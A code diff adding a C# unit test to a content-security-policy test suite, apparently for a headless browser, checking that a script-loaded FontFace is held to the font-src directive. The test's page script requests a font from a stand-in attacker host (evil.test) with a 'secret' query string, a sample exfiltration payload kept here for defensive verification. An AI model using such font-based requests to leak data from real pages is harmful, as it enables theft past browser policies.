@@ -201,6 +201,17 @@ public sealed class ContentSecurityPolicyTests
         Assert.Equal(["header", "method", "options", "sync", "upload", "xhr"], Log(page).Split('|').Order(StringComparer.Ordinal));
     }
 
+    [Theory]
+    [InlineData("script-src 'nonce-n'; font-src 'self'", 1)]
+    [InlineData("script-src 'nonce-n'", 2)]
+    public void A_font_that_script_loads_is_held_to_font_src(string policy, int requests)
+    {
+        var server = new Server();
+        using HeadlessPage page = Load(server, "<script nonce=n>new FontFace('X', 'url(https://evil.test/?secret)').load().catch(() => console.log('no'))</script>", policy);
+        Assert.Equal(requests, server.Sent.Count);
+        Assert.Equal("no", Log(page));
+    }
+
     [Fact]
     public void A_preflighted_request_is_checked_again_at_each_redirect()
     {
